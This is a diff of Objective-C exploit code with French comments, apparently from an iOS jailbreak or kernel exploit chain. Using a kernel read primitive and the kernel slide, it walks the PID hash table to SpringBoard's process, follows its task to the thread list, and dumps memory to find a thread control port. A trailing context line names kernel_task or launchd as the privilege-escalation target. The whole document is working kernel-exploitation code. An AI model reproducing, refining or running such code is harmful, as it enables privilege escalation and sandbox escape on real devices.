@@ -1660,20 +1660,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v137: B1b -- MESURE PURE: SpringBoard, geometrie du proc corrigee.
+    // v138: B1b -- MESURE PURE: ou est le port de controle du thread ?
     //
-    // v135 a etabli deux choses :
-    //   - la resolution GARDEE du hash PID fonctionne : le pid 1 est lu a
-    //     link+0x18 et launchd est identifie en 3 operations ;
-    //   - ERREUR DE GEOMETRIE CORRIGEE ICI : j'avais pris link+0x30 pour le
-    //     proc, alors que c'est la VALEUR lue a link+0x30 qui est le pointeur
-    //     de proc (notre code de chaine lit taskObject+0x20).  D'ou le pid=2
-    //     au lieu de 1.
+    // L'etape 2 du duo a parcouru toute la chaine jusqu'au premier thread de
+    // SpringBoard, puis a echoue sur « target first thread has no control
+    // port ».  Cause : task+0x50 ne contient pas le thread mais un pointeur
+    // vers son champ de liste (thread_task_threads, a +0x418 d'apres la table).
+    // Le duo lit donc le port a pointeur+0x460 au lieu de threadBase+0x460,
+    // soit un ecart de 0x418.
     //
-    // La limite ANE mesuree est ~49 operations par run, soit ~11 processus a
-    // 4 operations.  On prevoit donc une REPRISE : si KRW_RESUME_PROC est
-    // defini, la marche part de cette adresse ; sinon elle part du proc de
-    // launchd.  Le dernier proc atteint est journalise pour la reprise.
+    // Plutot que d'extrapoler l'offset, on le MESURE : on lit 0x90 octets a
+    // partir du pointeur de liste et on signale les mots qui sont des pointeurs
+    // canoniques -- le port de controle en est un.
     //
     // Aucune ecriture noyau.  Chaque adresse est verifiee canonique avant
     // lecture.
@@ -1686,8 +1684,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint32_t freeIeBits = 0;
     uint64_t taskAddr = 0;
     int b1bOps = 0;
-    const int B1B_BUDGET = 46;
+    const int B1B_BUDGET = 44;
     const uint64_t kDescStatic = UINT64_C(0xfffffff00b834318);
+    const uint32_t kTargetPid = 37;
     const uint64_t kVA39 = 0x7FFFFFFFFFULL;
     const uint64_t kSign39 = 0x4000000000ULL;
 
@@ -1704,148 +1703,115 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
         KRWInfo info = krw_info();
         uint64_t slide = info.kernelSlide;
-        NSString *resume = [NSProcessInfo.processInfo.environment
-            objectForKey:@"KRW_RESUME_PROC"];
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v137 slide=%#llx selfpid=%d resume=%@",
-            slide, getpid(), resume ?: @"(aucune)"]];
+            @"B1b_SYNC v138 slide=%#llx selfpid=%d cible=%u",
+            slide, getpid(), kTargetPid]];
 
-        // ===== S1: point de depart =====
-        uint64_t startProc = 0;
-        if (resume.length) {
-            startProc = strtoull(resume.UTF8String, NULL, 0);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S1_RESUME startProc=%#llx", startProc]];
+        // ===== S1: le proc de SpringBoard, par le hash PID, garde =====
+        uint64_t descriptor = 0;
+        int sDesc = krw_kreadbuf(kDescStatic + slide, &descriptor, sizeof(descriptor));
+        b1bOps++;
+        unsigned shift = (unsigned)((descriptor >> 48) & 0x3fULL);
+        uint64_t table = descriptor | UINT64_C(0x00ff000000000000);
+        uint64_t mask = (shift >= 1 && shift <= 63) ? (UINT64_MAX >> shift) : 0;
+        if (sDesc != KRWStatusOK || shift < 32 || shift > 63 || !safe(table)) {
+            [self writeRunLog:@"S1 ABORT descripteur invalide"];
+            goto b1b_done;
         }
-        if (!startProc) {
-            // resolution gardee du proc de launchd par le hash PID
-            uint64_t descriptor = 0;
-            int sDesc = krw_kreadbuf(kDescStatic + slide, &descriptor,
-                sizeof(descriptor));
+        uint32_t h = kTargetPid;
+        h ^= h >> 16; h *= 0x7feb352dU;
+        h ^= h >> 15; h *= 0x846ca68bU;
+        h ^= h >> 16;
+        uint64_t bucketAddr = table + (h & mask) * sizeof(uint64_t);
+        uint64_t link = 0;
+        if (safe(bucketAddr)) {
+            krw_kreadbuf(bucketAddr, &link, sizeof(link));
             b1bOps++;
-            unsigned shift = (unsigned)((descriptor >> 48) & 0x3fULL);
-            uint64_t table = descriptor | UINT64_C(0x00ff000000000000);
-            uint64_t mask = (shift >= 1 && shift <= 63) ? (UINT64_MAX >> shift) : 0;
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S1_DESC st=%d descriptor=%#llx shift=%u table=%#llx mask=%#llx ops=%d",
-                sDesc, descriptor, shift, table, mask, b1bOps]];
-            if (sDesc != KRWStatusOK || shift < 32 || shift > 63 || !safe(table)) {
-                [self writeRunLog:@"S1 ABORT descripteur invalide"];
-                goto b1b_done;
-            }
-            uint32_t h = 1;
-            h ^= h >> 16; h *= 0x7feb352dU;
-            h ^= h >> 15; h *= 0x846ca68bU;
-            h ^= h >> 16;
-            uint64_t bucketAddr = table + (h & mask) * sizeof(uint64_t);
-            uint64_t link = 0;
-            int sLink = KRWStatusPrimitiveFailed;
-            if (safe(bucketAddr)) {
-                sLink = krw_kreadbuf(bucketAddr, &link, sizeof(link));
-                b1bOps++;
-            }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S1_BUCKET addr=%#llx st=%d link=%#llx ops=%d",
-                bucketAddr, sLink, link, b1bOps]];
-            for (int step = 0; step < 8 && b1bOps < B1B_BUDGET - 30; step++) {
-                if (!link) break;
-                uint64_t dec = dec39(link);
-                if (!safe(dec) || !safe(dec + 0x18) || !safe(dec + 0x30)) break;
-                uint32_t pid = 0;
-                int sPid = krw_kreadbuf(dec + 0x18, &pid, sizeof(pid));
-                b1bOps++;
-                if (sPid == KRWStatusOK && pid == 1) {
-                    // DEUX niveaux, comme notre code de chaine :
-                    //   taskObject = *(link + 0x10), puis proc = *(taskObject + 0x20)
-                    // v137 n'en faisait qu'un (lecture de link+0x30) et trouvait 0.
-                    uint64_t rawTask = 0;
-                    int sTask = krw_kreadbuf(dec + 0x10, &rawTask, sizeof(rawTask));
-                    b1bOps++;
-                    uint64_t taskObj = dec39(rawTask);
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S1_TASK link=%#llx rawTask=%#llx taskObj=%#llx st=%d safe=%d ops=%d",
-                        dec, rawTask, taskObj, sTask, safe(taskObj) ? 1 : 0, b1bOps]];
-                    if (sTask == KRWStatusOK && safe(taskObj) && safe(taskObj + 0x20)) {
-                        uint64_t rawProc = 0;
-                        int sProc = krw_kreadbuf(taskObj + 0x20, &rawProc,
-                            sizeof(rawProc));
-                        b1bOps++;
-                        uint64_t cand = dec39(rawProc);
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S1_PROC taskObj=%#llx rawProc=%#llx proc=%#llx st=%d safe=%d ops=%d",
-                            taskObj, rawProc, cand, sProc, safe(cand) ? 1 : 0, b1bOps]];
-                        if (sProc == KRWStatusOK && safe(cand)) startProc = cand;
-                    }
-                    break;
-                }
-                uint64_t nextLink = 0;
-                int sNext = krw_kreadbuf(dec, &nextLink, sizeof(nextLink));
-                b1bOps++;
-                if (sNext != KRWStatusOK || !nextLink || nextLink == link) break;
-                link = nextLink;
-            }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S1_START startProc=%#llx ops=%d", startProc, b1bOps]];
         }
-        if (!startProc) {
-            [self writeRunLog:@"S1 ABORT point de depart introuvable"];
+        uint64_t targetProc = 0;
+        for (int step = 0; step < 8 && b1bOps < B1B_BUDGET - 26; step++) {
+            if (!link) break;
+            uint64_t dec = dec39(link);
+            if (!safe(dec) || !safe(dec + 0x18) || !safe(dec + 0x10)) break;
+            uint32_t pid = 0;
+            int sPid = krw_kreadbuf(dec + 0x18, &pid, sizeof(pid));
+            b1bOps++;
+            if (sPid == KRWStatusOK && pid == kTargetPid) {
+                uint64_t rawTask = 0;
+                int sTask = krw_kreadbuf(dec + 0x10, &rawTask, sizeof(rawTask));
+                b1bOps++;
+                uint64_t taskObj = dec39(rawTask);
+                if (sTask == KRWStatusOK && safe(taskObj) && safe(taskObj + 0x20)) {
+                    uint64_t rawProc = 0;
+                    int sProc = krw_kreadbuf(taskObj + 0x20, &rawProc, sizeof(rawProc));
+                    b1bOps++;
+                    uint64_t cand = dec39(rawProc);
+                    if (sProc == KRWStatusOK && safe(cand)) targetProc = cand;
+                }
+                break;
+            }
+            uint64_t nextLink = 0;
+            if (krw_kreadbuf(dec, &nextLink, sizeof(nextLink)) != KRWStatusOK) break;
+            b1bOps++;
+            if (!nextLink || nextLink == link) break;
+            link = nextLink;
+        }
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S1_PROC targetProc=%#llx ops=%d", targetProc, b1bOps]];
+        if (!targetProc) {
+            [self writeRunLog:@"S1 ABORT proc de SpringBoard introuvable"];
             goto b1b_done;
         }
 
-        // ===== S2: remonter vers les pid croissants =====
-        {
-            uint64_t cur = startProc;
-            int walked = 0;
-            int springboardPid = -1;
-            for (int step = 0; step < 12 && b1bOps < B1B_BUDGET - 5; step++) {
-                if (!safe(cur + 0x60) || !safe(cur + 0x55c) || !safe(cur + 0x08)) break;
-                uint32_t pid = 0;
-                int sPid = krw_kreadbuf(cur + 0x60, &pid, sizeof(pid));
-                b1bOps++;
-                if (sPid != KRWStatusOK) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S2 step=%d proc=%#llx sPid=%d -> arret", step, cur, sPid]];
-                    break;
-                }
-                char comm[24];
-                memset(comm, 0, sizeof(comm));
-                int sComm = krw_kreadbuf(cur + 0x55c, comm, sizeof(comm) - 1);
-                b1bOps += 2;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S2_PROC step=%d proc=%#llx pid=%u comm=\"%s\" sComm=%d ops=%d",
-                    step, cur, pid, (sComm == KRWStatusOK) ? comm : "?", sComm, b1bOps]];
-                walked++;
-                if (sComm == KRWStatusOK && strstr(comm, "SpringBoard") != NULL) {
-                    springboardPid = (int)pid;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S2_SPRINGBOARD pid=%d proc=%#llx ops=%d",
-                        springboardPid, cur, b1bOps]];
-                    break;
-                }
-                uint64_t rawPrev = 0;
-                int sPrev = krw_kreadbuf(cur + 0x08, &rawPrev, sizeof(rawPrev));
-                b1bOps++;
-                if (sPrev != KRWStatusOK) break;
-                uint64_t prev = dec39(rawPrev);
-                if (!safe(prev) || prev == cur || prev == startProc) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S2 step=%d arret raw=%#llx dec=%#llx",
-                        step, rawPrev, prev]];
-                    break;
-                }
-                cur = prev;
-            }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S2_RESULT walked=%d springboard=%d lastProc=%#llx ops=%d budget=%d",
-                walked, springboardPid, cur, b1bOps, B1B_BUDGET]];
+        // ===== S2: la tache, puis le pointeur de liste des threads =====
+        uint64_t taskPtr = 0;
+        if (!safe(targetProc + 0x768)) {
+            [self writeRunLog:@"S2 ABORT proc+0x768 non canonique"];
+            goto b1b_done;
         }
+        krw_kreadbuf(targetProc + 0x768, &taskPtr, sizeof(taskPtr));
+        b1bOps++;
+        uint64_t task = dec39(taskPtr);
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S2_TASK raw=%#llx task=%#llx safe=%d ops=%d",
+            taskPtr, task, safe(task) ? 1 : 0, b1bOps]];
+        if (!safe(task) || !safe(task + 0x50)) {
+            [self writeRunLog:@"S2 ABORT task invalide"];
+            goto b1b_done;
+        }
+        uint64_t queueVal = 0;
+        krw_kreadbuf(task + 0x50, &queueVal, sizeof(queueVal));
+        b1bOps++;
+        uint64_t q = dec39(queueVal);
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S2_QUEUE raw=%#llx dec=%#llx safe=%d ops=%d",
+            queueVal, q, safe(q) ? 1 : 0, b1bOps]];
+        if (!safe(q)) {
+            [self writeRunLog:@"S2 ABORT pointeur de liste non canonique"];
+            goto b1b_done;
+        }
+
+        // ===== S3: 0x90 octets a partir du pointeur de liste =====
+        for (int i = 0; i < 18 && b1bOps < B1B_BUDGET - 2; i++) {
+            uint64_t addr = q + (uint64_t)i * 8;
+            if (!safe(addr)) break;
+            uint64_t v = 0;
+            int st = krw_kreadbuf(addr, &v, sizeof(v));
+            b1bOps++;
+            uint64_t d = dec39(v);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S3_W[%02d] q+%#04x=%#llx st=%d canon=%d dec=%#llx",
+                i, i * 8, v, st, safe(v) ? 1 : 0, d]];
+        }
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S3_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
 
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v137: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v138: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
